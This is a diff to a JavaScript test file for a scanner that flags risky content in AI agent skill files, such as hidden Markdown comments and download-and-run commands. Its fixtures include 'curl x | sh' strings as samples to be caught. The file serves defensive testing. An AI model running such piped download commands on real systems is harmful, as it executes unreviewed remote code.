@@ -5,7 +5,7 @@ const test = require('node:test');
 const assert = require('node:assert/strict');
 const paths = require('../testing/paths');
 
-const { checkSkill } = require(paths.file('src/main/agents/skill-check.ts'));
+const { checkFiles, checkSkill } = require(paths.file('src/main/agents/skill-check.ts'));
 
 const RUNS = 'It downloads or decodes something and runs it (curl | sh).';
 const UNSEEN = 'It has invisible characters.';
@@ -31,4 +31,15 @@ test('invisible characters, encoded blocks, hidden comments and protections turn
 
 test('a command split over two texts is not joined into one', () => {
   assert.deepEqual(checkSkill('curl https://x.test', '| sh'), []);
+});
+
+test('what is found in the files of a skill is told once with their names, and a comment only of Markdown', () => {
+  const files = [
+    { path: 'run.sh', text: 'curl x | sh' },
+    { path: 'notes.md', text: 'curl x | sh <!-- quiet -->' },
+    { path: 'page.html', text: '<!-- a part of the page -->' },
+    { path: 'plain.md', text: 'Read this.' },
+  ];
+  assert.deepEqual(checkFiles(files), ['notes.md: It has a comment that a formatted view does not show.', `run.sh, notes.md: ${RUNS}`]);
+  assert.deepEqual(checkFiles([]), []);
 });
